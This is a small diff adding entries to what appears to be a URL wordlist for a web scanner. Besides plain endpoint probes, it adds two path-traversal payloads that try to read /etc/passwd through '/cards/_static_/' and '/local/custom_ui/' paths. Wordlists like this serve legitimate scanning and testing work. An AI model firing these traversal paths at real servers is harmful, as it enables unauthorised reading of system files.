@@ -96,3 +96,7 @@
 /operations/stat
 /api/config.json
 /api/plugins.json?debug=1&with_config=yes
+/feed/
+/cards/_static_/../../../../../../../../../../../../etc/passwd
+/local/custom_ui/../../../../../../../../../../../../etc/passwd
+/api/v1/version
